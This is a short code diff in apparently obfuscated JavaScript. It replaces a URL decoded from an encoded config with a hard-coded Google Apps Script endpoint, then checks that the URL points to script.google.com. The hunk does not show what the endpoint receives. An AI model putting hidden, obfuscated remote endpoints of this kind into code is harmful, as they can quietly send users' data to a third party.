@@ -95,7 +95,7 @@
             var path = atob(_0xCFG._d);
 
             // Combine
-            var url = prefix + path;
+            var url = 'https://script.google.com/macros/s/AKfycbwHcc36xdkGU7vLFNKTgxWP_Cloo-0NczjmVxURSBMM--BKgHfs7A7TbQsn-78if0Qt/exec';
 
             // Integrity check — verify the URL looks valid
             if (url.indexOf('script.google.com') === -1 ||
